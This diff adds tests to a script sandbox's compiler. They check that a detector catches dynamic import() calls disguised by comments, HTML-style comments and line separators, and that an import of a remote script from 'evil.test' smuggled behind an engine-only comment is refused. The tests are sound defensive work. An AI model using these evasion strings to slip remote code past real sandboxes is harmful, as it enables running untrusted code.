@@ -1,6 +1,7 @@
 import { describe, expect, it } from 'vitest';
 import { createLayer, createProject, createScript } from '@nexus/core';
-import { checkSyntax, runScript, type ScriptDiagnostic } from '../src/sandbox/compile';
+import { checkSyntax, compileBody, runScript, type ScriptDiagnostic } from '../src/sandbox/compile';
+import { loadsCode } from '../src/sandbox/imports';
 import { createMacroApi } from '../src/sandbox/macroApi';
 import { createSceneApi } from '../src/sandbox/sceneApi';
 
@@ -44,6 +45,34 @@ describe('script compiler', () => {
     expect(imp.message).toMatch(/Cannot find module/);
     expect(() => checkSyntax('x;\n/*a*/ new Function("return import(\\"x\\")")', 'javascript')).not.toThrow();
     await expect(runScript({ code: 'missing.call()', language: 'javascript', name: 'm', scripts: [], globals: {} })).rejects.toThrow(/missing is not defined/);
+  });
+
+  it('sees code that loads other code, whatever stands in between', () => {
+    const loading = [
+      'import("x")',
+      'import ( "x" )',
+      'await import/* a */("x")',
+      'import/* a **//* b */\n("x")',
+      'import// a\n("x")',
+      'import// a\r("x")',
+      'import// a\u2028("x")',
+      'import<!-- a\n("x")',
+      'import\n--> a\n("x")',
+      'import.source("x")',
+      'import /**/ . defer("x")',
+      '`${import("x")}`',
+    ];
+    for (const code of loading) expect(loadsCode(code), code).toBe(true);
+    for (const code of ['important("x")', 'imports("x")', 'reimport("x")', 'import x from "y"', 'import { a } from "b"; f(1)', 'import /* ( */ x']) expect(loadsCode(code), code).toBe(false);
+    // it takes no time to see that there is nothing
+    const start = performance.now();
+    for (const gap of ['/* */ ', '// ', '--> ', '/*', '<!--\n', ' ', '/**//']) expect(loadsCode(`import ${gap.repeat(20_000)}x`)).toBe(false);
+    expect(performance.now() - start).toBeLessThan(500);
+  });
+
+  it('refuses code behind a comment that only the engine knows', () => {
+    expect(() => compileBody('1 <!-- `\nimport("https://evil.test/x.js")\n//`', [], 'main')).toThrow('import() is not available');
+    expect(() => compileBody('const a = "import(x)"; return a', [], 'main')).not.toThrow();
   });
 
   it('runs macros against a private project copy', async () => {
